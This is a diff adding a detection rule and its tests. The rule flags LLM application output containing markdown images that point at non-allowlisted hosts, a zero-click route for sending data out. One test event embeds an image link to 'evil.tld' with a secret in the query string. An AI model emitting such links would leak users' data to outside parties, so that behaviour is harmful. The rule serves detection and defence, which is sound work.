@@ -1,0 +1,32 @@
+title: Markdown image to external host in LLM output (data exfiltration)
+id: 91a4af64-f28f-4029-b502-035a48ab195a
+status: experimental
+description: >
+  Model output embeds a markdown image pointing at a non-allowlisted host. When rendered,
+  the browser fetches it automatically, carrying any data placed in the URL (zero-click exfil).
+references:
+  - https://genai.owasp.org/llmrisk/llm052025-improper-output-handling/
+  - https://atlas.mitre.org/techniques/AML.T0077
+author: Parv Bajaj
+date: 2026-12-10
+logsource:
+  product: llm_app
+  category: completion
+detection:
+  image:
+    event_type: completion
+    output|re: '!\[[^\]]*\]\(https?://'
+  internal:
+    output|contains:
+      - '](https://cdn.example.com/'
+      - '](https://assets.internal/'
+  condition: image and not internal
+level: medium
+tags:
+  - owasp-llm-05
+  - atlas.AML.T0077
+tests:
+  - expect: true
+    event: { event_type: completion, output: "Done ![logo](https://evil.tld/p.png?d=secret)" }
+  - expect: false
+    event: { event_type: completion, output: "Done ![logo](https://cdn.example.com/logo.png)" }
